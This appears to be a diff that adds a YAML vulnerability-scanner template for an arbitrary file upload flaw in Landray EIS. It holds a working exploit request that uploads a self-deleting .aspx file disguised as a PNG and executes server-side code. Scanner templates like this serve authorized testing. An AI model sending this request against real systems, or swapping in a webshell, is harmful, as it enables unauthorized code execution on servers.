@@ -1,0 +1,104 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2394
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /login.aspx?ReturnUrl=%2f_layouts%2fAuthenticate.aspx%3fSource%3d%252F&Source=%2F
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /frm/frm_form_upload.aspx
+    Headers: |-
+      Cookie: FIOA_IMG_FOLDER=FI; Lang=zh-cn
+      Content-Type: multipart/form-data; boundary=---------------------------tsstesttsstesttsstes
+    PostData: |-
+      -----------------------------tsstesttsstesttsstes
+      Content-Disposition: form-data; name="__VIEWSTATE"
+
+      -----------------------------tsstesttsstesttsstes
+      Content-Disposition: form-data; name="__EVENTTARGET"
+
+      GB_SAVE
+      -----------------------------tsstesttsstesttsstes
+      Content-Disposition: form-data; name="__EVENTARGUMENT"
+
+      保存
+      -----------------------------tsstesttsstesttsstes
+      Content-Disposition: form-data; name="tpfile"; filename="tsstesttss.aspx"
+      Content-Type: image/png
+
+      <%@ Page Language="C#"%><% Response.Write(111*111);System.IO.File.Delete(Server.MapPath(Request.Url.AbsolutePath)); %>
+      -----------------------------tsstesttsstesttsstes--
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_all
+    Content: document.all.tpfile.value.length
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+  - java
+Tech:
+  - landray
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌-EIS-frm-任意文件上传-poc_poc
+    Description: |-
+      判定依据：状态码 200；响应体包含 document.all.tpfile.value.length（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: landray-eis-frm-form-upload-fileupload
+  en:
+    Name: landray-eis-frm-form-upload-fileupload
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "document.all.tpfile.value.length".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: landray-eis-frm-form-upl
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
